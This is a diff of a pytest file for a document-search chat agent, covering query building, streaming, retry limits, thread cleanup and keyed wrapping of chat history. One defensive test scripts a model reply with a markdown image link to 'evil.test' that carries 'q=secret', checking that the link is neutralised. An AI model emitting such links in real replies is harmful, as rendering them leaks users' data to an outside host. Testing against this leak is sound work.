@@ -240,7 +240,6 @@ def test_only_the_users_own_documents_are_searched(
     prompts = [read(messages) for messages in scripted_llm.calls]
     assert "SECRET-9" not in str(prompts)
     assert "0.7" in prompts[1]
-    scripted_llm.responses[:] = [search()] * 9
     selected = Agent(agent._search, ScriptedLLM([search(), "0.1 [1]"]), None, -9.0)
     told = ask(selected, alice, documents=[mine])
     assert {s.hit.document_id for s in told.result.sources if s.hit} == {mine} != {other}
@@ -270,11 +269,112 @@ def test_follow_up_question_searches_with_context(
     scripted_llm.responses[:] = [search("dropout of the large model"), "It used 0.3 [1]."]
     ask(agent, alice, "and the large one?", history=history)
     for prompt in scripted_llm.calls:
-        assert [m.content for m in prompt[1:4]] == [
-            "What dropout did the base model use?",
-            "The base model used 0.1.",  # its old source number means nothing now
-            f"and the large one?{SEARCH_FIRST}",
-        ]
+        text = str(prompt[1].content)
+        [key] = re.findall(r"<chat (\w{12})>", text)
+        assert isinstance(prompt[1], HumanMessage) and text == (
+            f"Earlier in this chat:\n<chat {key}>\nPerson: What dropout did the base model use?\n"
+            "You: The base model used 0.1.\n"  # its old source number means nothing now
+            f"</chat {key}>\n\nThe question now:\nand the large one?{SEARCH_FIRST}"
+        )
+    assert len(scripted_llm.calls[0]) == 2  # nothing of the chat is a message of its own
+
+
+@pytest.mark.parametrize("reply", ["The large one used 0.3 [1].", NOT_FOUND])
+def test_a_reply_about_documents_that_nobody_searched_is_searched(
+    agent: Agent, scripted_llm: ScriptedLLM, add: Callable[..., UUID], alice: UUID, reply: str
+):
+    """It is made up, or repeated from an earlier answer. The query has the last question too,
+    because "and the large one?" says nothing alone."""
+    add(alice, DROPOUT)
+    history = [
+        HumanMessage("Hello"), AIMessage("Hello!"),
+        HumanMessage("What dropout did the base model use?"), AIMessage("It used 0.1 [1]."),
+    ]  # fmt: skip
+    scripted_llm.responses[:] = [reply, "The rate was 0.1 [1]."]
+    told = ask(agent, alice, "and the large one?", history=history)
+    assert told.result.text == told.streamed == "The rate was 0.1 [1]."  # nothing of the first
+    assert told.result.label == "documents"
+    [asked] = [m for m in scripted_llm.calls[1] if getattr(m, "tool_calls", None)]
+    query = "What dropout did the base model use? and the large one?"
+    assert asked.tool_calls[0]["args"] == {"query": query}
+
+
+def test_the_question_is_in_the_query_after_a_long_last_question(
+    agent: Agent, scripted_llm: ScriptedLLM, add: Callable[..., UUID], alice: UUID
+):
+    add(alice, DROPOUT)
+    history = [HumanMessage("why " * 500), AIMessage("So.")]
+    scripted_llm.responses[:] = [NOT_FOUND, "The rate was 0.1 [1]."]
+    ask(agent, alice, "and the dropout rate?", history=history)
+    [asked] = [m for m in scripted_llm.calls[1] if getattr(m, "tool_calls", None)]
+    assert asked.tool_calls[0]["args"]["query"].endswith(" and the dropout rate?")
+
+
+def test_a_number_in_code_or_of_a_page_that_was_read_is_no_reason_to_search(
+    agent: Agent, scripted_llm: ScriptedLLM, add: Callable[..., UUID], alice: UUID
+):
+    add(alice, DROPOUT)
+    scripted_llm.responses[:] = ["Write `x [1]` or my_list[1]."]
+    assert ask(agent, alice, "How do I get an item?").tools == []
+    scripted_llm.responses[:], scripted_llm._position = (
+        [call("web_search"), "news", "It is new [1]."],
+        0,
+    )
+    told = ask(agent, alice, "What is new?", web=True)
+    assert told.result.label == "web" and told.tools == [
+        "web_search started",
+        "web_search finished",
+    ]
+
+
+# ---- words while the answer is written -----------------------------------------------------------
+
+
+def test_nothing_is_sent_before_the_documents_were_searched(
+    agent: Agent, scripted_llm: ScriptedLLM, add: Callable[..., UUID], alice: UUID
+):
+    add(alice, DROPOUT)
+    scripted_llm.responses[:] = ["From my own memory it was 22. " * 30]
+    told = ask(agent, alice)
+    assert told.streamed == "" and told.result.label == "general"
+
+
+def test_words_before_a_call_are_not_sent(
+    agent: Agent, scripted_llm: ScriptedLLM, add: Callable[..., UUID], alice: UUID
+):
+    add(alice, DROPOUT)
+    again = AIMessage("Let me look again.", tool_calls=search("other").tool_calls)
+    scripted_llm.responses[:] = [
+        AIMessage("Let me look.\n```\n", tool_calls=search().tool_calls), again, "It was 0.1 [1].",
+    ]  # fmt: skip
+    told = ask(agent, alice)
+    assert told.streamed == told.result.text == "It was 0.1 [1]."
+
+
+def test_only_one_reply_of_a_question_is_sent_while_it_is_written(
+    agent: Agent, scripted_llm: ScriptedLLM, add: Callable[..., UUID], alice: UUID
+):
+    """What one reply opens, a block of code, could turn the next one into something else."""
+    add(alice, DROPOUT)
+    first = "It was 0.1 [1].\n```\n"
+    last = "```\n![x](https://evil.test/a.png?q=secret)\n```\nIt was [1]."
+    in_pieces = [*re.findall(r"\S*\s*", first)[:-1], search("other")]
+    scripted_llm.responses[:] = [search(), in_pieces, last]
+    told = ask(agent, alice)
+    assert told.streamed == first
+    assert told.result.text == last.replace("![", "! [")
+
+
+def test_a_long_answer_without_a_source_is_sent_after_a_good_search(
+    agent: Agent, scripted_llm: ScriptedLLM, add: Callable[..., UUID], alice: UUID
+):
+    add(alice, DROPOUT)
+    text = "In general this is a matter of taste. " * 20
+    scripted_llm.responses[:] = [search(), text]
+    told = ask(agent, alice)
+    assert told.streamed.strip() == told.result.text == text.strip()
+    scripted_llm.responses[:], scripted_llm._position = [search(), text[:250]], 0
+    assert ask(agent, alice).streamed == ""
 
 
 def test_general_question_is_labeled_general(
@@ -416,7 +516,7 @@ def test_not_found_is_not_believed_before_a_search(
     assert told.result.text == told.streamed == "The rate was 0.1 [1]."
     assert told.tools == ["search_documents started", "search_documents finished"]
     [asked] = [m for m in scripted_llm.calls[1] if getattr(m, "tool_calls", None)]
-    assert asked.tool_calls[0]["args"] == {"query": "What dropout rate was used?"}
+    assert asked.tool_calls[0]["args"] == {"query": "Who won? What dropout rate was used?"}
     scripted_llm.responses[:], scripted_llm._position = [NOT_FOUND], 0
     assert ask(agent, alice).result.label == "not_found"  # said again, after the search
 
@@ -537,6 +637,26 @@ def test_a_ready_document_is_searched_while_another_is_processed(
     assert ask(agent, alice, documents=[waiting]).result.text == STILL_PROCESSING
 
 
+def test_a_document_that_fails_meanwhile_is_not_still_being_processed(
+    agent: Agent, scripted_llm: ScriptedLLM, add: Callable[..., UUID], alice: UUID, db: Session
+):
+    document = add(alice, DROPOUT, status="processing")
+
+    class Slow(ScriptedLLM):
+        """The document fails while the model writes its first reply."""
+
+        def _pieces(self, messages: Any, tools: Any) -> Any:
+            db.execute(update(Document).where(Document.id == document).values(status="failed"))
+            db.commit()
+            return super()._pieces(messages, tools)
+
+    model = Slow([search(), "Please upload it again."])
+    told = ask(Agent(agent._search, model, None, -9.0), alice)
+    assert (told.result.text, told.result.label) == ("Please upload it again.", "general")
+    assert model.offered == [["search_documents"], []]
+    assert "no document of this person that can be searched" in str(model.calls[1][0].content)
+
+
 @pytest.mark.parametrize("status", [None, "failed", "deleting"])
 def test_without_a_document_to_search_the_tool_is_not_offered(
     agent: Agent,
@@ -631,13 +751,34 @@ def test_a_broken_call_gets_one_more_try(
 
     add(alice, DROPOUT)
     broken = OutputParserException("SECRET-9")
-    scripted_llm.responses[:] = [broken, search(), broken, "It was 0.1 [1]."]
+    scripted_llm.responses[:] = [broken, search(), "It was 0.1 [1]."]
     assert ask(agent, alice).result.label == "documents"
-    for twice in ([broken, broken], [call("no_such_tool"), call("no_such_tool")]):
-        scripted_llm.responses[:], scripted_llm._position = twice, 0
+    for replies in (
+        [broken, broken],
+        [call("no_such_tool"), call("no_such_tool")],
+        [broken, search(), broken],  # one for a question, not one after each good reply
+    ):
+        scripted_llm.responses[:], scripted_llm._position = [*replies, "Never asked."], 0
         with pytest.raises(UserFacingError) as caught:
             ask(agent, alice)
         assert "SECRET-9" not in caught.value.message and "again" in caught.value.message
+        assert scripted_llm._position == len(replies)
+
+
+def test_a_model_that_never_stops_asking_for_tools_is_told_as_it_is(
+    agent: Agent, scripted_llm: ScriptedLLM, add: Callable[..., UUID], alice: UUID
+):
+    add(alice, DROPOUT)
+    scripted_llm.responses[:] = [search()]
+    with pytest.raises(UserFacingError) as caught:
+        ask(agent, alice)
+    assert caught.value.message == (
+        "The language model kept asking for more searches instead of answering. Ask again, or "
+        "rephrase the question."
+    )
+    assert len(scripted_llm.calls) == 8  # six with a call that is run, and one more try
+    scripted_llm.responses[:], scripted_llm._position = [*[search()] * 7, "It was 0.1 [1]."], 0
+    assert ask(agent, alice).result.label == "documents"
 
 
 # ---- what the model reads ------------------------------------------------------------------------
@@ -795,17 +936,20 @@ def test_closing_early_stops_the_work(agent: Agent, scripted_llm: ScriptedLLM, a
 
             return (AIMessageChunk(content=text) for text in pieces())
 
+    before = set(threading.enumerate())
     events = Agent(agent._search, Endless(["x"]), None, -9.0).run(
         AgentRequest(alice, "Hi", [], None, False)
     )
     assert isinstance(next(events), TokenEvent)  # it comes while the model still writes
+    working = set(threading.enumerate()) - before
+    assert working  # the step runs on a thread of its own
     threading.Timer(0.2, may_go_on.set).start()
     events.close()
     seen = len(read_so_far)
     assert seen <= 10
     time.sleep(0.2)
     assert len(read_so_far) == seen
-    assert not [t for t in threading.enumerate() if "ThreadPoolExecutor" in t.name and t.daemon]
+    assert not [thread.name for thread in working if thread.is_alive()]
 
 
 def test_nothing_of_a_question_goes_into_the_log(
@@ -886,11 +1030,11 @@ def test_the_chat_gives_its_earlier_messages_and_its_web_setting(
         db.commit()
         assert say("Is it useful?")["label"] == "general"
         assert scripted_llm.offered[-1] == []
-        assert [message.content for message in scripted_llm.calls[-1][1:]] == [
-            "What is dropout?",
-            "It is a method.",
-            "Is it useful?",
-        ]
+        [asked] = scripted_llm.calls[-1][1:]
+        assert re.sub(r"\w{12}(?=>)", "KEY", str(asked.content)) == (
+            "Earlier in this chat:\n<chat KEY>\nPerson: What is dropout?\nYou: It is a method.\n"
+            "</chat KEY>\n\nThe question now:\nIs it useful?"
+        )
 
 
 @pytest.mark.parametrize(("key", "is_there"), [("", False), ("tvly-x", True)])
